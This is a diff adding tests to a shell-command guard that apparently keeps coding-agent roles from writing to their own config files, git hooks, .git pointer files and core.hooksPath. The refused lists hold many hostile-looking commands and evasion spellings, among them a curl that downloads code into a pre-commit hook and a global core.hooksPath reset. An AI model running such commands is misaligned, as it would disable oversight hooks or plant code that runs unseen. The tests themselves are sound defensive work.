@@ -2002,6 +2002,97 @@ test('a writer’s name in a plain read of a protected file is only a word', () 
   for (const role of ALL_ROLES) assert.deepEqual(wrongRows(refused, allowed)(role), [], role);
 });
 
+// #5111: inside a quoted command line the quote after a file's name is escaped
+test('a fenced file in escaped quotes inside a command line is still that file', () => {
+  const files = ['.claude/settings.json', '.codex/hooks.json', '.codex/config.toml', 'opencode.json', '.git/config', '.gitconfig', '.git/hooks/pre-commit'];
+  const refused = files.flatMap((f) => [
+    `bash -c "echo x | tee -a \\"${f}\\""`, `bash -c "cp x \\"${f}\\""`, `bash -c "sed -i s/a/b/ \\"${f}\\""`, `sh -c "rm \\"${f}\\""`,
+    `bash -c "bash -c \\"cp x \\\\\\"${f}\\\\\\"\\""`,
+    // the PR 308 review's shapes: a move, and a redirect
+    `bash -c "mv x \\"${f}\\""`, `bash -c "echo x > \\"${f}\\""`, `bash -c "echo x >> \\"${f}\\""`, `sh -c "cat x >\\"${f}\\""`, `bash -c "bash -c \\"echo x > \\\\\\"${f}\\\\\\"\\""`,
+  ]);
+  const allowed = files.flatMap((f) => [`bash -c "cat \\"${f}\\""`, `bash -c "grep -n x \\"${f}\\""`, `bash -c "cp a b; cat \\"${f}\\""`]);
+  for (const role of ALL_ROLES) assert.deepEqual(wrongRows(refused, allowed)(role), [], role);
+});
+
+// #5111: a separator inside a quoted target ends no command, so the writer and the name belong together
+test('a writer is judged with a quoted target that holds a separator', () => {
+  const files = ['.claude/settings.json', '.codex/hooks.json', 'opencode.json', '.git/config', '.git/hooks/pre-commit'];
+  const refused = files.flatMap((f) => [
+    `cp x "a;b/../${f}"`, `tee "a;b/../${f}"`, `cp x 'a|b/../${f}'`, `sed -i s/a/b/ "a|b/../${f}"`, `echo x | tee -a "a&b/../${f}"`, `cp x "a;b/${f}"`,
+    `cp x "a b;c/../${f}"`, `Copy-Item x "a b&c/../${f}"`, `bash -c "cp x \\"a;b/../${f}\\""`, `bash -c 'cp x "a|b/../${f}"'`,
+  ]);
+  const allowed = [
+    ...files.flatMap((f) => [`grep -n x "a;b/../${f}"`, `cat 'a|b/../${f}'`, `bash -c "cat \\"a;b/../${f}\\""`, `grep -E "a|b" ${f}`, `echo "a;b" && cat ${f}`]),
+    'bash -c "rm -rf /tmp/x; cat .claude/settings.json"', 'bash -c "cd /repo; cat docs/../.claude/settings.json"', 'sed -i "s|x|y|" notes.md; cat .git/config',
+    'cp "a;b" /tmp/x && cat .codex/config.toml', `cb log 1 "tee 'a|b/../.claude/settings.json' is refused"`,
+  ];
+  for (const role of ALL_ROLES) assert.deepEqual(wrongRows(refused, allowed)(role), [], role);
+  for (const role of ['builder', 'lead']) assert.deepEqual(wrongRows([], [`git commit -m 'cp x "a;b/../.git/config" is refused'`])(role), [], role);
+});
+
+// #5111: hooks run code, a .git file points git at another folder, and GIT_DIR names the folder with both
+test('no seat writes a git hooks folder, a .git file or the config GIT_DIR names', () => {
+  const refused = [
+    'echo x > .git/hooks/pre-commit', 'cp x .git/hooks/pre-commit', 'chmod +x .git/hooks/pre-commit', 'tee .git/hooks/pre-push < x', 'rm .git/hooks/pre-commit', 'mv x .git/hooks',
+    'sed -i s/a/b/ .git/hooks/pre-commit', 'cp x ../wt/.git/hooks/post-checkout', 'cp x .git/modules/m/hooks/pre-commit', 'cp x .git/worktrees/w/hooks/pre-commit',
+    String.raw`Set-Content -Path .git\hooks\pre-commit -Value x`, 'cp x ".git/ho""oks/pre-commit"', 'echo x > ".git/hooks/pre-commit"', 'echo x > "a b/../.git/hooks/pre-commit"',
+    'cd repo && cp x .git/hooks/pre-commit',
+    'echo "gitdir: /tmp/x" > .git', 'echo x >.git', 'echo x > ../wt/.git', 'echo x > "a b/../.git"', 'cp x ../wt/.git', 'mv x .git', 'cp x .git 2>/dev/null', 'cp x "../wt/.git"',
+    'ln -sf /tmp/x ../wt/.git', 'tee .git < x', `Set-Content .git 'gitdir: x'`, `Set-Content -Path .git -Value 'gitdir: x'`, `'gitdir: x' | Out-File .git`,
+    'Copy-Item x -Destination .git -Force', 'bash -c "cp x .git"', 'bash -c "cp x \\".git\\""', 'cp x .git # note', 'copy x .git /Y', 'cp x .git < /dev/null',
+    'Copy-Item x .git -ErrorAction Stop', 'Copy-Item x -Destination:.git', 'dd if=x of=.git', 'Move-Item x .git', 'New-Item -ItemType File -Path .git -Value x', 'cp x .git && ls', '(cp x .git)',
+    // spellings of the folder, and a separator in a quoted path that .. takes out again
+    'cp x GIT~1/config', 'cp x .git./config', 'cp x .GIT/Hooks/pre-commit', 'x>.git/hooks/pre-commit', 'cp x "$GIT_DIR"/config', 'ln -s /tmp/h .git/hooks', 'rm -rf .git/hooks',
+    'cp x "$(git -C ../wt rev-parse --absolute-git-dir)/config"', 'cp x `git rev-parse --git-dir`/hooks/x', 'curl https://x.test/h -o .git/hooks/pre-commit',
+    'cp x ".git/a;b/../config"', 'cp x ".claude/a;b/../settings.json"', 'cd "a;b/../.claude" && cp x settings.json',
+    // a .git file put down by a call
+    `[IO.File]::WriteAllText('.git','gitdir: x')`, `[IO.File]::CreateText('../wt/.git')`, `node -e "require('fs').writeFileSync('.git','x')"`, `python3 -c "open('.git','w').write('x')"`,
+    `python3 -c "Path('../wt/.git').write_text('x')"`, '(gi .git/hooks/pre-commit).Delete.Invoke()', 'gi $GIT_DIR/config | % Delete',
+    'echo x > $GIT_DIR/config', 'cp x "$GIT_DIR/config"', 'tee ${GIT_DIR}/hooks/x', 'echo x >> "$GIT_COMMON_DIR/config"', String.raw`Set-Content $env:GIT_DIR\config x`,
+    String.raw`copy x %GIT_DIR%\config`, 'cp x "${GIT_DIR:-.git}/config"', 'cp x "$(git rev-parse --git-dir)/hooks/pre-commit"', 'cp x "$(git rev-parse --git-common-dir)/config"',
+    'echo x > "$(git rev-parse --git-path hooks)/pre-commit"', 'cp x $(git rev-parse --git-path config)',
+    'git config core.hooksPath x', 'git config -f .git/config core.hooksPath x', 'git config --file=.git/config core.hooksPath x', 'git config --file .git/config core.hooksPath x',
+    'git config --global core.hooksPath /dev/null', 'git config set core.hooksPath x', 'git config --add core.HooksPath x', 'git -C ../wt config core.hooksPath x',
+    'bash -c "git config core.hooksPath x"', 'git config --replace-all core.hooksPath x', 'git config -f x.cfg core.hooksPath x',
+  ];
+  const allowed = [
+    'cat .git/hooks/pre-commit', 'ls .git/hooks', 'ls .git/hooks | grep -v sample', 'grep -rn x .git/hooks', 'test -x .git/hooks/pre-commit && echo y', 'cat .git', 'cat ../wt/.git',
+    'cat "$GIT_DIR/config"', 'ls $GIT_DIR/hooks', 'cat "$(git rev-parse --git-dir)/hooks/pre-commit"', 'git status', 'echo x > .gitignore', 'cp x .gitattributes', 'cp x repo.git',
+    'cp x .github/workflows/a.yml', 'echo x > "a b/../.git/info/exclude"', 'cp x src/hooks/a.ts', 'cp x kit/hooks.md', 'tar --exclude=.git -czf /tmp/a.tgz .',
+    'tar --exclude .git -czf /tmp/a.tgz .', 'rsync -a --exclude .git ./ /tmp/c/', 'rsync -a ./ /tmp/c/ --exclude .git', 'rsync -a ./ /tmp/c/ --exclude=.git',
+    String.raw`Copy-Item . C:\tmp\x -Recurse -Exclude .git`, 'rm -rf /tmp/clone/.git', 'cp -r .git /tmp/backup', 'cp -r /tmp/a/.git/info /tmp/b', 'find . -name .git', 'du -sh .git',
+    'cp x y; ls .git', 'git config core.hooksPath', 'git config --get core.hooksPath', 'git config --get core.hooksPath 2>/dev/null', 'git config get core.hooksPath',
+    'git config --unset core.hooksPath', 'git config --list', 'git config -f .git/config user.name x', 'grep -rn "core.hooksPath" cli/',
+    'git config --show-origin core.hooksPath', 'git config core.hooksPath || echo none', 'git config --default .husky core.hooksPath', 'git config --type=path core.hooksPath',
+    'mv .git .git.bak', 'docker cp x:/app/.git /tmp/x', 'cp -r repo/.git/ /tmp/x', String.raw`robocopy src dst /E /XD .git`, String.raw`Copy-Item -Recurse -Exclude .git,node_modules . C:\tmp\x`,
+    'zip -r out.zip . -x .git', 'echo "see .git/hooks for details" | tee notes.txt', 'rm -rf .git', 'mkdir -p /tmp/x/.git', 'cat .git | tee /tmp/out', 'ls .git > /tmp/list.txt',
+    'GIT_DIR=.git git log > out.txt', 'cp x $GITHUB_DIR/config', 'cp x .git-blame-ignore-revs', 'tee -a .git/info/exclude < x', 'cp -r hooks docs/', 'cp hooks/session-start.mjs /tmp/',
+    `node -e "require('fs').readFileSync('.git','utf8')"`, `python3 -c "print(open('.git').read())"`, `[IO.File]::ReadAllText('.git')`, '(gi .git/hooks/pre-commit).Length',
+    'cb log 1 "cp x $GIT_DIR/config is refused; git config core.hooksPath x too"',
+  ];
+  for (const role of ALL_ROLES) assert.deepEqual(wrongRows(refused, allowed)(role), [], role);
+  const messages = ['git commit -m "docs: cp x .git/hooks/pre-commit and echo x > .git are refused"', 'git commit -m "fix: git config core.hooksPath x is refused"'];
+  for (const role of ['builder', 'lead']) assert.deepEqual(wrongRows([], messages)(role), [], role);
+});
+
+test('long runs of dots, git words, quotes and separators are judged in time', () => {
+  const n = 40000;
+  for (const c of [`x ${'.'.repeat(n * 8)} .git`, `x ${'.g'.repeat(n * 3)}`, `x ${'. '.repeat(n * 3)}.git`, `cp ${'.git '.repeat(n)}`, `cp x ${'.git/'.repeat(n)}`, `${'cp '.repeat(n)}.git`,
+    `cp x ${'--exclude '.repeat(n)}.git`, `cp x .git${' '.repeat(n * 5)}y`, `cp x .git ${'>a '.repeat(n)}`, `cp x ${'"a;'.repeat(n)} .git`, `cp x "${';'.repeat(n * 5)} .git`,
+    `cp x "${'a;/../'.repeat(n)}" .git`, `cp x "${'..'.repeat(n * 3)} .codex`, `cp x ${'"'.repeat(n * 5)}.. .codex`, `cp x "${'/'.repeat(n * 5)}.. .codex`,
+    // (tee here: a long backslash run beside a search or copy word is slow in another rule, #5115)
+    `tee x ${'\\'.repeat(n * 5)}" .git/config`, `tee x .git/config${'\\'.repeat(n * 5)}`, `tee x .claude${'\\'.repeat(n * 5)}x`, `tee x "$GIT_DIR${'\\'.repeat(n * 5)}`, `cp x ${'$GIT_DIR'.repeat(n)}`, `cp x ${'git rev-parse '.repeat(n / 2)}config`,
+    `cp x ${'$GIT_DIR:'.repeat(n)} config`, `cp x ${'rev-parse --a '.repeat(n / 2)}config`, `cp x .git${'.'.repeat(n * 5)}x`, `cp x "${' -dest:'.repeat(n)}.git`, `cp x .git ${'-exclude '.repeat(n)}`, `cp x .git ${'/xd '.repeat(n)}`,
+    `cp .git -dest${':'.repeat(n * 5)}x`, `cp .git -dest${' '.repeat(n * 5)}x`, `cp .git ${'of='.repeat(n * 2)}x`, `cp .git ${'"of='.repeat(n)}x`, `cp .git -exclude${'='.repeat(n * 5)}`, `cp .git ${'-ea:'.repeat(n * 2)}`,
+    `cp .git ${'<'.repeat(n * 5)}`, `cp .git ${'#'.repeat(n * 5)}`,
+    `cp x git${' '.repeat(n * 5)}rev-parse config`, `${'git config core.hooksPath '.repeat(n / 4)}`]) {
+    const t = process.hrtime.bigint();
+    shell(c, 'builder');
+    assert.ok(Number(process.hrtime.bigint() - t) / 1e6 < 5000, c.slice(0, 40));
+  }
+});
+
 test('a long run of linker words, paths and redirects into substitutions is judged in time', () => {
   for (const c of [`x .codex ${'/bin/'.repeat(30000)}`, `x .codex ${'bin/r'.repeat(30000)}`, `x .codex ${'\\'.repeat(100000)}rm`, `fsutil ${'a '.repeat(60000)}.codex`, `${'fsutil '.repeat(20000)}.codex`,
     `.codex ${'File.'.repeat(30000)}`, `.codex ${'>$('.repeat(30000)}`, `.codex >$(${'(a)'.repeat(40000)}`, `.codex ${'>"'.repeat(40000)}`, `.codex >"${'a'.repeat(200000)}`, `.codex ${'>`'.repeat(40000)}`, `.codex >${'$(a)'.repeat(30000)}`,
